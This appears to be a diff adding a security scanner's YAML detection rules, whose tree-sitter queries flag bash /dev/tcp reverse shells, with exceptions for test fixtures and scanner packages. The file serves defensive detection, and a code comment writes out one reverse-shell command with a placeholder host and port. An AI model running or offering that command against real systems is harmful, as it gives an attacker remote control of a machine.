@@ -1,0 +1,105 @@
+# Bash /dev/tcp magic-fd reverse shell redirect.
+defaults:
+  for: [shell]
+  platforms: [linux, macos]
+  attack: T1059.004
+traits:
+- id: shell-interactive-dev-tcp-command
+  desc: Shell TCP redirection with stdin fd bridge
+  crit: suspicious
+  conf: 0.99
+  if:
+    type: tree-sitter
+    query: "((redirected_statement\n  body: (command\n    name: (command_name) @shell\n\
+      \    argument: (word) @flag)\n  redirect: (file_redirect\n    destination: (word)
+      @endpoint\n    destination: (number) @zero) @redirect\n  . redirect: (file_redirect\n\
+      \    destination: (number) @one) @stdin) @payload\n  (#match? @shell \"^(/bin/)?(ba)?sh$\"\
+      )\n  (#eq? @flag \"-i\")\n  (#eq? @zero \"0\")\n  (#eq? @one \"1\")\n  (#match?
+      @redirect \"^(&>|>&)\")\n  (#match? @stdin \"^[<>]&[ \\\\t]*1$\")\n  (#match?
+      @endpoint \"^/dev/tcp/[^ \\\\t\\\\r\\\\n]+/[0-9]+$\"))\n"
+  unless:
+  - id: metadata/package/testing/harness/unit::go-test-without-process-launch
+  - id: well-known/tool/detection/ai-agent/skilltotal::skilltotal-shell-command-fixture-context
+  - id: metadata/parent/scripts::python
+  # The hostile dev-tcp composites already skip shell-typed probe lists via
+  # command-injection-recon-probe-lines; the leaf finding skips them too
+  # (guardianwaf testdata/attacks/cmdi.txt, sha256:02d09f0dc8d6).
+  - id: metadata/format/command-input-corpus::command-injection-recon-probe-lines
+  - id: shell-command-fixture-context
+  - id: well-known/tool/detection/security-scanner-identity::ks-aur-test-or-crate-member
+  downgrade:
+    scope: archive
+    any:
+    - id: objectives/command-and-control/reverse-shell/dev-tcp/literal::dev-tcp-scanner-package-context
+    - id: well-known/tool/detection/spoor::spoor-scanner-context
+- id: shell-interactive-dev-tcp-fd-bridge
+  desc: Interactive shell bridged to TCP via fd
+  crit: suspicious
+  conf: 0.99
+    # `bash -i 5<>/dev/tcp/H/P 0<&5 1>&5 2>&5`: one read-write socket fd
+    # becomes the shell's stdin, stdout and stderr. A parsed statement keeps
+    # quoted examples and comments out.
+  if:
+    type: tree-sitter
+    query: |
+      ((redirected_statement
+        body: (command
+          name: (command_name) @shell
+          argument: (word) @flag)) @payload
+        (#match? @shell "^(/bin/)?(ba)?sh$")
+        (#eq? @flag "-i")
+        (#match? @payload "[0-9]<>[ \\t]*/dev/tcp/[^ \\t\\r\\n/]+/[0-9]+")
+        (#match? @payload "0<&[0-9]")
+        (#match? @payload "1>&[0-9]"))
+  unless:
+  - id: metadata/package/testing/harness/unit::go-test-without-process-launch
+  - id: metadata/package/testing/harness/fixture/expectation::shell-spec-case-file-context
+  - id:
+      metadata/package/testing/security-tests/scanner/cases::rust-scanner-payload-unit-test
+  - id: well-known/tool/detection/ai-agent/skilltotal::skilltotal-shell-command-fixture-context
+  downgrade:
+    scope: archive
+    any:
+    - id:
+        well-known/tool/detection/agent/cc-audit::cc-audit-source-package-identity
+    # SkillTotal's corpus quotes the `bash -i 5<>/dev/tcp` form as data too.
+    - id: well-known/tool/detection/ai-agent/skilltotal::skilltotal-scanner-context
+# The two traits above fix the redirect order. An interactive shell whose own
+# redirects name a TCP address and take its input from a descriptor is the same
+# act in any order, and behind any command that only detaches it. Without the
+# input side the shell only sends its output away.
+- id: shell-interactive-tcp-redirect
+  desc: Interactive shell statement redirects to TCP
+  crit: suspicious
+  conf: 0.99
+  if:
+    type: tree-sitter
+    query: |
+      ((redirected_statement
+        body: (command) @command
+        redirect: (file_redirect destination: (_) @endpoint)) @payload
+        (#match? @payload "(<&|0>&)[ \\t]*[0-9]|<>[ \\t]*\"?/dev/tcp/[^;]*0<&")
+        (#match? @command "^((nohup|setsid|exec|sudo|env)[ \\t]+)*([^ \\t]*/)?[bdzk]?a?sh[ \\t]+-i\\b")
+        (#match? @endpoint "^\"?/dev/tcp/[^ \\t\\r\\n/]+/[^ \\t\\r\\n/]+$"))
+  unless:
+  - id: metadata/package/testing/harness/unit::go-test-without-process-launch
+  - id: well-known/tool/detection/ai-agent/skilltotal::skilltotal-shell-command-fixture-context
+  - id: metadata/parent/scripts::python
+  - id: metadata/format/command-input-corpus::command-injection-recon-probe-lines
+  - id: shell-command-fixture-context
+  - id: well-known/tool/detection/security-scanner-identity::ks-aur-test-or-crate-member
+  downgrade:
+    scope: archive
+    any:
+    - id: objectives/command-and-control/reverse-shell/dev-tcp/literal::dev-tcp-scanner-package-context
+    - id: well-known/tool/detection/spoor::spoor-scanner-context
+composite_rules:
+# Shared file-local evidence that a parsed shell command is a fixture.
+- id: shell-command-fixture-context
+  desc: Shell command occurs in a test fixture or detection snapshot
+  crit: exception
+  any:
+  - id: metadata/package/testing/harness/fixture/expectation::shell-spec-case-file-context
+  - id: metadata/package/testing/security-tests/scanner/cases::rust-scanner-payload-unit-test
+  - id: metadata/format/security-corpus/snapshot::detection-snapshot-fixture-corpus
+  - id: well-known/tool/detection/agent/pluginspector::shell-fixture-member-context
